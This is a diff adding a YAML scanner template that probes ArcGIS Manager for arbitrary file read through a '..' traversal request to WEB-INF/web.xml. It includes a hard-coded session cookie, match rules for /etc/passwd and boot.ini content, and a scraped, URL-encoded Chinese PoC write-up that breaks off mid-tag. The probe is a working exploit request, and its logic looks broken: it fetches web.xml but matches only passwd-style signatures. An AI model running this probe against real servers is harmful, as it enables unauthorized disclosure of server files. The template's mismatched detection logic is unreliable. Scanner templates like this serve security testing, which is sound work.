@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-5282'
+Name: 'ArcGISmanager存在任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/arcgis/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:121.0) Gecko/20100101 Firefox/121.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Cookie: rsaPublicKey=null; JSESSIONID=B469B7A5C37F7DA97D60C11D6656B2FD
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/arcgis/manager/3370/js//../WEB-INF/web.xml'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:121.0) Gecko/20100101 Firefox/121.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Cookie: rsaPublicKey=null; JSESSIONID=B469B7A5C37F7DA97D60C11D6656B2FD
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ArcGISmanager存在任意文件读取漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EArcGIS manager存在任意文件读取漏洞%3C/h1%3E
+  %3Ch1%3E一、漏洞简介%3C/h1%3E
+  %3Cp%3EEsri ArcGIS Enterprise是美国环境系统研究所（Esri）公司的一套GIS（地理信息系统）的基础软件系统。该系统支持制图和可视化、分析以及数据管理等。ArcGIS产品线为用户提供一个可伸缩的，全面的GIS平台。ArcObjects包含了许多的可编程组件，从细粒度的对象（例如单个的几何对象）到粗粒度的对象（例如与现有ArcMap文档交互的地图对象）涉及面极广，这些对象为开发者集成了全面的GIS功能。ArcGIS manager存在任意文件读取漏洞。%3C/p%3E
+  %3Ch1%3E二、影响版本%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3EArcGIS%3C/li%3E
+  %3C/ul%3E
+  %3Ch1%3E三、资产测绘%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3Ehuterapp.name=="ArcGIS"%3C/li%3E
+  %3Cli%3E特征%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718540151160830.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3E四、漏洞复现%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /arcgis/ HTTP/1.1
+  Host: {hostname}
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:121.0) Gecko/20100101 Firefox/121.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  Cookie: rsaPublicKey=null; JSESSIONID=B469B7A5C37F7DA97D60C11D6656B2FD
+  Upgrade-Insecure-Requests: 1
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718540151208331.png" alt="
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-8719）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108719
+  https://www.yuque.com/xiaokp7/ocvun2/uoq1dszafttim0de
+  https://www.yuque.com/xiaokp7/ocvun2/uoq1dszafttim0de%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718540151160830.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ArcGISmanager存在任意文件读取漏洞
+    Description: |
+      【语料描述】ArcGISmanager存在任意文件读取漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EArcGIS manager存在任意文件读取漏洞%3C/h1%3E
+      %3Ch1%3E一、漏洞简介%3C/h1%3E
+      %3Cp%3EEsri ArcGIS Enterprise是美国环境系统研究所（Esri）公司的一套GIS（地理信息系统）的基础软件系统。该系统支持制图和可视化、分析以及数据管理等。ArcGIS产品线为用户提供一个可伸缩的，全面的GIS平台。ArcObjects包含了许多的可编程组件，从细粒度的对象（例如单个的几何对象）到粗粒度的对象（例如与现有ArcMap文档交互的地图对象）涉及面极广，这些对象为开发者集成了全面的GIS功能。ArcGIS manager存在任意文件读取漏洞。%3C/p%3E
+      %3Ch1%3E二、影响版本%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3EArcGIS%3C/li%3E
+      %3C/ul%3E
+      %3Ch1%3E三、资产测绘%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3Ehuterapp.name=="ArcGIS"%3C/li%3E
+      %3Cli%3E特征%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718540151160830.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3E四、漏洞复现%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /arcgis/ HTTP/1.1
+      Host: {hostname}
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:121.0) Gecko/20100101 Firefox/121.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      Cookie: rsaPublicKey=null; JSESSIONID=B469B7A5C37F7DA97D60C11D6656B2FD
+      Upgrade-Insecure-Requests: 1
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718540151208331.png" alt="
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-8719）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-8719)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-8719). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
